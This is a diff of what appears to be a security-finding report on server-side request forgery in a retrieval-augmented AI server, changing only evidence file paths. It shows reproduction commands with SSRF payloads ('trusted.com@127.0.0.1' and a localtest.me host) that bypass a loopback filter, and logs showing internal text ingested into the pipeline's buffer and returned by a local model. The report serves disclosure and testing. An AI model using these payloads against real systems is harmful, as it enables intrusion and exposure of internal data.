@@ -34,13 +34,13 @@ So a filter that blocks the text `127.0.0.1` is not enough. The check must resol
 **How to reproduce:**
 
 ```
-python3 evidence/01-ssrf/target_server.py 9099 evidence/01-ssrf/target_access.log &
+python3 submission/evidence/01-ssrf/target_server.py 9099 submission/evidence/01-ssrf/target_access.log &
 uv run uvicorn apps.server:create_app --factory --host 0.0.0.0 --port 8000 &
 curl -sS -X POST http://localhost:8000/query -H 'Content-Type: application/json' \
   -d '{"query":"http://trusted.com@127.0.0.1:9099/documentation","top_k":3}'
 ```
 
-Result (`evidence/01-ssrf/output.txt`):
+Result (`submission/evidence/01-ssrf/output.txt`):
 
 ```
 $ curl ... /query
@@ -67,7 +67,7 @@ CurationPipeline: Ingested 1 -> Accepted 1 (100.0%)
 ExperienceReplayBuffer: Added 1/1 web documents (Total: 1, Quarantined: 0)
 ```
 
-With a local model running (`qwen2.5:1.5b`, Apple M1, 8 GB RAM), the internal text came back inside the generated answer (`evidence/01-ssrf/output-generation.txt`):
+With a local model running (`qwen2.5:1.5b`, Apple M1, 8 GB RAM), the internal text came back inside the generated answer (`submission/evidence/01-ssrf/output-generation.txt`):
 
 ```
 $ curl ... /query {"query":"http://localtest.me:9099/internal-gen/documentation","top_k":1}
